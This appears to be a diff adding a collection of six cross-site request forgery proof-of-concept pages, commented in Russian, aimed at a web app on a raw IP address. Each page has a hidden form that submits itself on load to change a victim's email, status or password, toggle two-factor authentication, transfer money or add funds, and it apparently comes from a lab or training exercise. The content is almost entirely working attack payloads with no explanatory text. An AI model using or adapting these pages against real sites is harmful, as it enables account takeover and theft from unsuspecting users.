@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>...</title>
+</head>
+<body>
+    <form id="csrf-form" 
+          action="http://5.129.245.211:5000/update-profile" 
+          method="POST" 
+          style="display:none;">
+        <input type="text" name="email" value="dadadadaddada@va.com">
+    </form>
+    
+    <script>
+        window.onload = function() {
+            document.getElementById('csrf-form').submit();
+        };
+    </script>
+</body>
+</html>
+
+<!-- смена телефона ^->
+
+<!-- смена статуса -->
+ <!DOCTYPE html>
+<html>
+<head>
+    <title>...</title>
+</head>
+<body>
+    <form id="csrf-form" 
+          action="http://5.129.245.211:5000/update-preferences" 
+          method="POST" 
+          style="display:none;">
+        <input type="text" name="status" value="vip">
+    </form>
+    
+    <script>
+        window.onload = function() {
+            document.getElementById('csrf-form').submit();
+        };
+    </script>
+</body>
+</html>
+
+<!-- изменение пароля -->
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>...</title>
+</head>
+<body>
+    <form id="csrf-form" 
+          action="http://5.129.245.211:5000/change-password" 
+          method="POST" 
+          style="display:none;">
+        <input type="text" name="new_password" value="123">
+    </form>
+    
+    <script>
+        window.onload = function() {
+            document.getElementById('csrf-form').submit();
+        };
+    </script>
+</body>
+</html>
+
+<!-- двухфакт -->
+ <!DOCTYPE html>
+<html>
+<head>
+    <title>...</title>
+</head>
+<body>
+    <form id="csrf-form" 
+          action="http://5.129.245.211:5000/toggle-2fa" 
+          method="POST" 
+          style="display:none;">
+        
+    </form>
+    
+    <script>
+        window.onload = function() {
+            document.getElementById('csrf-form').submit();
+        };
+    </script>
+</body>
+</html>
+
+<!-- перевод деняк -->
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>...</title>
+</head>
+<body>
+    <form id="csrf-form" 
+          action="http://5.129.245.211:5000/transfer" 
+          method="POST" 
+          style="display:none;">
+        <input type="text" name="amount" value="100">
+	<input type="text" name="target_user" value="dasha">
+    </form>
+    
+    <script>
+        window.onload = function() {
+            document.getElementById('csrf-form').submit();
+        };
+    </script>
+</body>
+</html>
+
+<!-- заработать деняк -->
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>...</title>
+</head>
+<body>
+    <form id="csrf-form" 
+          action="http://5.129.245.211:5000/add-funds" 
+          method="POST" 
+          style="display:none;">
+        <input type="text" name="amount" value="1000000000000000">
+    </form>
+    
+    <script>
+        window.onload = function() {
+            document.getElementById('csrf-form').submit();
+        };
+    </script>
+</body>
+</html>
